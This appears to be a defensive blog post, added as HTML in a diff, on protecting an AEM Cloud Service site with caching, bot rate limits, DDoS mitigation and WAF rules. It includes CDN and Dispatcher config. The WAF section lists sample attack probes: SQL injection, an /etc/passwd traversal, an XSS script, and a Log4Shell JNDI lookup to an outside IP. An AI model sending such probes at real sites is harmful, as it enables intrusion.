@@ -1,0 +1,351 @@
+<section>
+    <div class="flex flex-col items-center min-h-screen">
+        <a href="/blogs.html" class="text-sm text-blue-500 hover:underline self-start ml-3 mt-3 md:ml-5 md:mt-5">&larr; Back to Blogs</a>
+        <h1 class="font-bold m-1 text-2xl md:text-xl md:m-5 text-center">
+            Securing AEM, Layer by Layer. Part 2: Handling Traffic Waves, DDoS, Bots and Malicious Requests
+        </h1>
+
+        <div class="flex flex-col justify-center md:min-h-96 m-5 md:m-1 text-xl w-full md:w-2/3">
+
+            <div class="m-5 p-4 bg-gray-100 rounded-lg text-base">
+                <p class="font-semibold">📚 Securing AEM, Layer by Layer</p>
+                <ol class="list-decimal ml-6 mt-2">
+                    <li><a class="text-blue-500 hover:underline" href="/blogs/aem-security-anonymous-traffic.html">Protecting a site where everyone is anonymous</a></li>
+                    <li><span class="font-semibold">Handling traffic waves: DDoS, bots and malicious requests</span> (you are here)</li>
+                    <li><a class="text-blue-500 hover:underline" href="/blogs/aem-security-authenticated-content.html">Managing authenticated content</a></li>
+                    <li><a class="text-blue-500 hover:underline" href="/blogs/aem-security-management-endpoints.html">Keeping management endpoints private</a></li>
+                </ol>
+            </div>
+
+            <h2 id="not-all-traffic-is-equal" class="font-bold text-2xl m-5">Not all traffic is the same</h2>
+
+            <p class="m-5">
+                <a class="text-blue-500 hover:underline" href="/blogs/aem-security-anonymous-traffic.html">Part 1</a> was about
+                deciding <span class="italic">which</span> doors are open. This part is about keeping those open doors
+                working when a lot of requests arrive at once. A sudden rise in traffic can mean very different things,
+                and each one has a different best answer:
+            </p>
+
+            <div class="m-5 overflow-x-auto">
+                <table class="table-auto w-full text-base border">
+                    <thead class="bg-gray-100">
+                        <tr><th class="border p-2 text-left">Kind of traffic</th><th class="border p-2 text-left">Stadium equivalent</th><th class="border p-2 text-left">Intent</th><th class="border p-2 text-left">Main tool</th></tr>
+                    </thead>
+                    <tbody>
+                        <tr><td class="border p-2">A real surge (a launch, a campaign)</td><td class="border p-2">Fans rushing the gates when they open</td><td class="border p-2">Good</td><td class="border p-2">Caching</td></tr>
+                        <tr><td class="border p-2">A bot wave (crawlers, scrapers, integrations)</td><td class="border p-2">One person sending 500 friends to stand in line and report back</td><td class="border p-2">Usually not hostile, just heavy</td><td class="border p-2">User-Agent rules, rate limits</td></tr>
+                        <tr><td class="border p-2">A DDoS attack</td><td class="border p-2">A crowd blocking the gates on purpose</td><td class="border p-2">Hostile: make the site unavailable</td><td class="border p-2">Adobe's CDN protection, cacheability, rate limits</td></tr>
+                        <tr><td class="border p-2">Malicious requests</td><td class="border p-2">A few people quietly trying the staff doors</td><td class="border p-2">Hostile: find a weakness</td><td class="border p-2">WAF</td></tr>
+                    </tbody>
+                </table>
+            </div>
+
+            <p class="m-5">
+                All the configuration below goes in the same <span class="font-mono bg-gray-100 px-1 rounded">cdn.yaml</span>
+                used in Part 1, deployed through a Cloud Manager config pipeline. Because config pipelines deploy in minutes,
+                these rules are also something you can adjust quickly when you need to.
+            </p>
+
+            <h2 id="caching-first" class="font-bold text-2xl m-5">Start with caching: the best protection for any wave</h2>
+
+            <div class="m-5 p-4 bg-blue-50 border-l-4 border-blue-500 rounded">
+                <p class="font-semibold">🎟️ Pre-printed programs</p>
+                <p>
+                    If every fan asks the box office to print a fresh program, the line never moves. If stacks of programs
+                    are already sitting at every gate, fans grab one and walk in. A cache "hit" is a pre-printed program:
+                    the CDN answers, and your AEM servers never even hear about the request.
+                </p>
+            </div>
+
+            <p class="m-5">
+                A request answered from cache can't put load on your origin, however many of them arrive. That makes the
+                <span class="font-semibold">cache hit ratio</span> the most useful single number to watch, and improving it
+                the most effective way to handle any kind of traffic wave, friendly or not. Before a big launch, check that
+                your key pages, images and client libraries are cacheable with sensible TTLs. Everything else in this post
+                is about the smaller share of requests that do reach the origin.
+            </p>
+
+            <h2 id="bot-waves" class="font-bold text-2xl m-5">Bot waves: software in a hurry</h2>
+
+            <p class="m-5">
+                The most common "wave" a public site sees isn't an attack at all. It's software: search engines, AI
+                crawlers, price-comparison services, monitoring tools, partner integrations. Most are legitimate. Some
+                are simply more enthusiastic than you'd like, and they often hit uncacheable URLs such as search or
+                availability endpoints, where every request does real work.
+            </p>
+
+            <p class="m-5">
+                Two tools handle this well:
+            </p>
+
+            <div class="m-5 flex justify-center">
+                <div class="bg-gray-900 text-green-400 font-mono text-sm p-4 rounded-lg overflow-x-auto w-full lg:w-4/5 whitespace-pre">data:
+  trafficFilters:
+    rules:
+      # Crawlers that identify themselves and that you have decided not to serve
+      - name: block-unwanted-bots
+        when:
+          reqHeader: user-agent
+          matches: "(?i).*(Bytespider|MJ12bot|ExamplePriceBot).*"
+        action: block
+
+      # Nobody needs more than ~20 uncached searches per second from one IP
+      - name: rate-limit-search
+        when:
+          allOf:
+            - reqProperty: tier
+              equals: publish
+            - reqProperty: path
+              like: "/content/mysite/*/search.results.json"
+        rateLimit:
+          limit: 20          # requests per second, per client IP, per CDN location
+          window: 10         # averaged over 10 seconds
+          count: fetches     # only count requests that reach the origin
+          penalty: 300       # over the limit: blocked for 5 minutes
+          groupBy:
+            - reqProperty: clientIp
+        action: block
+        alert: true</div>
+            </div>
+
+            <ul class="list-disc m-5 ml-12 space-y-2">
+                <li>
+                    <span class="font-mono bg-gray-100 px-1 rounded">count: fetches</span> counts only requests that reach
+                    the origin. A visitor refreshing a cached page doesn't count, because it costs you nothing.
+                </li>
+                <li>
+                    <span class="font-semibold">Group by client IP</span> so one heavy client is slowed down without
+                    affecting anyone else.
+                </li>
+                <li>
+                    <span class="font-semibold">User-Agent rules</span> work for crawlers that identify themselves honestly,
+                    which many do. Rate limits cover the rest.
+                </li>
+                <li>
+                    <span class="font-mono bg-gray-100 px-1 rounded">alert: true</span> notifies you when the rule triggers,
+                    so you hear about it from the system rather than from a graph.
+                </li>
+                <li>
+                    <span class="font-semibold">Be specific.</span> Prefer limiting a client or an endpoint over blocking a
+                    whole hosting provider or country. Large cloud providers also host your payment partners, your own mobile
+                    backends and your integrations.
+                </li>
+            </ul>
+
+            <h2 id="log-first" class="font-bold text-2xl m-5">Log first, then block</h2>
+
+            <p class="m-5">
+                How do you pick a number like "20 per second"? You measure it. Every traffic filter rule can use
+                <span class="font-mono bg-gray-100 px-1 rounded">action: log</span> instead of
+                <span class="font-mono bg-gray-100 px-1 rounded">block</span>. Ship new rules in log mode, look at the CDN logs
+                for a week or two to see who <span class="italic">would</span> have been blocked, adjust the thresholds so
+                real visitors are well below them, and then switch to <span class="font-mono">block</span>.
+            </p>
+
+            <p class="m-5">
+                A nice side effect: when a busy day comes, the rule is already written and tested. Turning it on is a
+                one-word change and a few-minute pipeline run.
+            </p>
+
+            <h2 id="ddos" class="font-bold text-2xl m-5">DDoS: keep expensive requests cheap</h2>
+
+            <p class="m-5">
+                A Distributed Denial of Service (DDoS) attack tries to make a site unavailable by sending more traffic than
+                it can handle, spread across many machines so no single one stands out. It helps to think of two kinds:
+            </p>
+
+            <ul class="list-disc m-5 ml-12 space-y-2">
+                <li>
+                    <span class="font-semibold">Volumetric, network-level floods.</span> Adobe's CDN for AEM as a Cloud
+                    Service absorbs these on its own, before any of your rules run. You don't need to configure anything for
+                    this part.
+                </li>
+                <li>
+                    <span class="font-semibold">Application-level floods.</span> Requests that look perfectly normal but are
+                    designed to be expensive, usually by avoiding the cache. This is where your configuration helps.
+                </li>
+            </ul>
+
+            <p class="m-5">
+                A classic application-level trick is adding a random query string to every request:
+                <span class="font-mono bg-gray-100 px-1 rounded">/events/tour.html?x=k29fj3</span>,
+                <span class="font-mono bg-gray-100 px-1 rounded">?x=pp01zq</span>, and so on. Each URL looks new, so each one
+                misses the cache.
+            </p>
+
+            <div class="m-5 p-4 bg-blue-50 border-l-4 border-blue-500 rounded">
+                <p class="font-semibold">📮 "Print my name on the cover"</p>
+                <p>
+                    Imagine visitors each asking for a program with their own name on the cover: none of the pre-printed
+                    stacks match. The answer is to notice the name doesn't change the program, and hand over a normal copy.
+                </p>
+            </div>
+
+            <p class="m-5">
+                You can do exactly that at two layers. At the CDN, a request transformation removes query parameters a page
+                doesn't use, before the cache lookup:
+            </p>
+
+            <div class="m-5 flex justify-center">
+                <div class="bg-gray-900 text-green-400 font-mono text-sm p-4 rounded-lg overflow-x-auto w-full lg:w-4/5 whitespace-pre">data:
+  requestTransformations:
+    rules:
+      # Pages under /events never use query parameters: drop them before the cache lookup
+      - name: strip-query-params-on-event-pages
+        when:
+          allOf:
+            - reqProperty: tier
+              equals: publish
+            - reqProperty: path
+              like: "/events/*"
+        actions:
+          - type: unset
+            queryParamMatch: ".*"
+
+  trafficFilters:
+    rules:
+      # Site-wide safety net: far above what any real visitor does
+      - name: rate-limit-origin-per-ip
+        when:
+          reqProperty: tier
+          equals: publish
+        rateLimit:
+          limit: 100
+          window: 10
+          count: fetches
+          penalty: 600
+          groupBy:
+            - reqProperty: clientIp
+        action: block
+        alert: true</div>
+            </div>
+
+            <p class="m-5">
+                And in the Dispatcher, <span class="font-mono bg-gray-100 px-1 rounded">/ignoreUrlParams</span> tells it which
+                parameters don't change the page, so those requests are served from the Dispatcher cache instead of being
+                rendered:
+            </p>
+
+            <div class="m-5 flex justify-center">
+                <div class="bg-gray-900 text-green-400 font-mono text-sm p-4 rounded-lg overflow-x-auto w-full lg:w-4/5 whitespace-pre"># dispatcher: cache rules for the publish farm
+/ignoreUrlParams {
+    /0001 { /glob "*" /type "allow" }       # ignore every parameter for caching...
+    /0002 { /glob "section" /type "deny" }  # ...except the ones that really change the page
+    /0003 { /glob "event" /type "deny" }
+}</div>
+            </div>
+
+            <p class="m-5">
+                Before stripping parameters, check your access logs to confirm which ones the page actually uses (marketing
+                tracking parameters, for example, are usually read in the browser, not by AEM). The two layers back each
+                other up: the CDN keeps most requests away from the Dispatcher, and the Dispatcher keeps the rest away from
+                AEM.
+            </p>
+
+            <h2 id="waf" class="font-bold text-2xl m-5">Malicious requests: the WAF</h2>
+
+            <p class="m-5">
+                Some requests aren't about volume at all. They're probes: attempts at SQL injection, path traversal,
+                cross-site scripting or known exploit patterns, often sent by automated scanners that try the same list
+                against every site on the internet.
+            </p>
+
+            <div class="m-5 flex justify-center">
+                <div class="bg-gray-900 text-green-400 font-mono text-sm p-4 rounded-lg overflow-x-auto w-full lg:w-4/5 whitespace-pre">GET /content/mysite/en/search.results.json?q=1'%20OR%20'1'='1
+GET /etc.clientlibs/../../etc/passwd
+GET /en.html?name=&lt;script&gt;alert(1)&lt;/script&gt;
+GET /en.html?q=${jndi:ldap://203.0.113.9/a}</div>
+            </div>
+
+            <p class="m-5">
+                A <span class="font-semibold">Web Application Firewall</span> (WAF) looks inside each request and recognises
+                these shapes. A rate limit counts <span class="italic">how many</span> requests a client sends; a WAF checks
+                <span class="italic">what</span> each request carries.
+            </p>
+
+            <div class="m-5 p-4 bg-blue-50 border-l-4 border-blue-500 rounded">
+                <p class="font-semibold">🛂 Turnstile and bag check</p>
+                <p>
+                    The rate limit is the turnstile: only so many people per second. The WAF is the bag check: it doesn't
+                    care how many people come in, only what they're carrying.
+                </p>
+            </div>
+
+            <p class="m-5">
+                In AEM as a Cloud Service, with the WAF-DDoS Protection or Enhanced Security license, you enable WAF checks by
+                adding <span class="font-mono bg-gray-100 px-1 rounded">wafFlags</span> to a traffic filter rule. A good
+                approach is to block the flags you're confident about and log the noisier ones until you've seen how they
+                behave with your own traffic:
+            </p>
+
+            <div class="m-5 flex justify-center">
+                <div class="bg-gray-900 text-green-400 font-mono text-sm p-4 rounded-lg overflow-x-auto w-full lg:w-4/5 whitespace-pre">data:
+  trafficFilters:
+    rules:
+      # Block the attack shapes you are confident about
+      - name: waf-block-known-attacks
+        when:
+          reqProperty: tier
+          in: ["author", "publish"]
+        action:
+          type: block
+          wafFlags:
+            - SQLI
+            - XSS
+            - TRAVERSAL
+            - CMDEXE
+            - CODEINJECTION
+            - LOG4J-JNDI
+            - BACKDOOR
+            - ATTACK-FROM-BAD-IP
+
+      # Watch the noisier signals until you know they are safe to block
+      - name: waf-log-suspicious
+        when:
+          reqProperty: tier
+          in: ["author", "publish"]
+        action:
+          type: log
+          wafFlags:
+            - SCANNER
+            - NOUA
+            - ABNORMALPATH</div>
+            </div>
+
+            <p class="m-5">
+                Flags like <span class="font-mono">SCANNER</span> or <span class="font-mono">NOUA</span> (no User-Agent) can
+                also match your own monitoring tools or a partner's integration, which is why they start in log mode. Your
+                application code should of course handle bad input safely too; the WAF simply means those requests never
+                need to reach it.
+            </p>
+
+            <h2 id="checklist" class="font-bold text-2xl m-5">Checklist</h2>
+
+            <div class="m-5 p-4 bg-gray-100 rounded-lg">
+                <ol class="list-decimal ml-6 space-y-2">
+                    <li><span class="font-semibold">Caching is your first line of defence.</span> Watch the cache hit ratio and improve it before a big event.</li>
+                    <li><span class="font-semibold">Most waves are software, not attacks.</span> Use User-Agent rules for honest crawlers and per-IP rate limits on origin fetches for the rest.</li>
+                    <li><span class="font-semibold">Be specific when blocking.</span> Limit a client or endpoint rather than a whole provider.</li>
+                    <li><span class="font-semibold">Keep expensive requests cheap.</span> Strip unused query parameters at the CDN and ignore them in the Dispatcher.</li>
+                    <li><span class="font-semibold">Use the WAF</span> for requests that carry attack patterns.</li>
+                    <li><span class="font-semibold">Log, look, then block.</span> Prepare rules in log mode so turning them on is a one-word change.</li>
+                </ol>
+            </div>
+
+            <p class="m-5">
+                Next, in <a class="text-blue-500 hover:underline" href="/blogs/aem-security-authenticated-content.html">Part 3</a>:
+                content that should only be visible to people who log in, and how to keep it fast.
+            </p>
+
+        </div>
+        <p class="m-5">
+            <a class="text-blue-500 hover:underline bg-gray-200 rounded-full px-2 py-1 inline-block m-2">#aem</a>
+            <a class="text-blue-500 hover:underline bg-gray-200 rounded-full px-2 py-1 inline-block m-2">#security</a>
+            <a class="text-blue-500 hover:underline bg-gray-200 rounded-full px-2 py-1 inline-block m-2">#cdn</a>
+            <a class="text-blue-500 hover:underline bg-gray-200 rounded-full px-2 py-1 inline-block m-2">#ddos</a>
+            <a class="text-blue-500 hover:underline bg-gray-200 rounded-full px-2 py-1 inline-block m-2">#waf</a>
+            <a class="text-blue-500 hover:underline bg-gray-200 rounded-full px-2 py-1 inline-block m-2">#ratelimiting</a>
+            <a class="text-blue-500 hover:underline bg-gray-200 rounded-full px-2 py-1 inline-block m-2">#bots</a>
+        </p>
+    </div>
+</section>
